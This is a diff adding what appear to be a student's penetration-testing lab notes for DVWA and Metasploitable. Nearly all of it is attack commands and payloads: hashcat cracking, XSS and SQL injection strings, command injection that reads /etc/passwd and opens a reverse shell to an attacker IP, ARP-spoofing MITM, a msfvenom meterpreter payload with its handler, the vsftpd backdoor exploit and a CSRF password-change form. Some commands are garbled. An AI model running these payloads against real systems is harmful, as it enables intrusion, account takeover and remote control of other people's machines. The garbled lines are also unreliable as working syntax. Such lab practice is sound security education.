@@ -1,0 +1,115 @@
+sudo apt install hashcat 
+
+echo -n "hello" | md5sum | tr -d ' -' > dvhashes.txt
+cat dvhashes.txt
+ls /usr/share/wordlists/ 
+sudo gunzip /usr/share/wordlists/rockyou.txt.gz 
+hashcat -m 0 -a 0 -o cracked_passwords.txt dvhashes.txt /usr/share/wordlists/rockyou.txt
+cat cracked_passwords.txt
+
+echo -n "hello" | sha256sum | tr -d ' -' > dvhashes.txt 
+ hashcat -m 1400 -a 3 -o cracked_passwords.txt dvhashes.txt ?a?a?a?a?a
+hashcat -m 1400 -a 3 dvhashes.txt ?u?1?1?1?1?1?1 --show 
+------------------------------------------------------------------------------------
+xss
+reflected:
+<script>alert("XSS Attack!");</script> 
+<script>alert(document.cookie);</script> 
+<script>alert("You are Hacked")</script> 
+ <script>alert('XSS Test');</script> 
+<img src="invalid-image" onerror="alert('XSS Alert');"> 
+ <a href="#" onclick="alert('XSS Click');"> Click me</a>
+stored:
+<script>document.body.innerHTML = "<h1>You've been hacked!</h1>";</script>
+<img src="nonexistent.jpg" onerror="alert('Stored XSS with img');"> 
+<div onmouseover="alert('Stored XSS on hover')"> Hover over this text!</div> 
+--------------------------------------------------------------------------------------------------------
+file uploads
+<?php echo "Hello from your PHP file!"; ?> 
+---------------------------------------------------------------------------------------------
+command injection
+192.168.47.92;ls 
+192.168.47.92; cat /etc/passwd  
+192.168.47.92; bash -i >& /dev/tcp/<kali-ip>/4444 0>&1   
+ip address && whoami 
+ ip address && ls -la 
+ ip address && ps aux 
+ ip address && ifconfig
+ ip address && mkdir dvs
+sudo vi /var/www/html/malicious.sh
+#! /bin/bash
+echo "i am hacker!"
+sudo  systemctl start apache2
+sudo  systemctl status apache2
+firefox--http;//192.168.56.103 /malicious.sh 
+dvwa--wget http://192.168.56.103 /malicious.sh
+
+----------------------------------------------------------------------------------------------------------
+mitm
+echo "1" > /proc/sys/net/ipv4/ip_forward
+cat  /proc/sys/net/ipv4/ip_forward
+iptables -t nat -A PREROUTING -p tcp --destination-port 80 -j REDIRECT --to-port 10000
+
+term2
+sudo su
+arpspoof -t  victim ip gateway ip
+
+term3 
+arpspoof -t  gateway ip victim ip
+---------------------------------------------------------------------------------------------------------------
+aqusition of data 
+
+ping windows ip
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=<Attacker_IP> LPORT=4444 -f exe -o  malware.exe
+msfconsole 
+use exploit/multi/handler 
+set payload windows/meterpreter/reverse_tcp 
+set LHOST <Attacker_IP> 
+set LPORT 4444
+exploit
+term2:
+python3 -m http://.server 9090
+
+for linux:
+wget http://kali-ip:9090 /malware.elf
+sha256sum malware.elf
+---------------------------------------------------------------------------------
+sql injection
+' OR '1'='1'  
+SELECT * FROM users WHERE id = 1' OR '1'='1 
+1' UNION SELECT null, table_name FROM information_schema.tables# 
+1' UNION SELECT null, column_name FROM information_schema.columns WHERE  table_name='SCHEMATA 
+
+sqlmap -l filename -all --level 3 --risk 3
+-------------------------------------------------------------------------------------------------------------------------------------------------------
+vulnerable services
+
+nmap -sV -A <Metasploitable_IP> 
+msfconsole
+search vsftpd
+use exploit/unix/ftp/vsftpd_234_backdoor  
+set RHOST <Metasploitable_IP> 
+exploit   
+ls
+background
+options
+sessions -i 1
+----------------------------------------------------------------------------------------------------------------------------------------------------
+csrf
+
+<html>
+<body>
+<h3>CSRF Lab Demonstration</h3>
+
+<form action="http://METASPLOITABLE-IP/dvwa/vulnerabilities/csrf/"
+      method="GET">
+
+<input type="hidden" name="password_new" value="labtest123">
+<input type="hidden" name="password_conf" value="labtest123">
+<input type="hidden" name="Change" value="Change">
+
+<input type="submit" value="Change Test Password">
+
+</form>
+</body>
+</html>
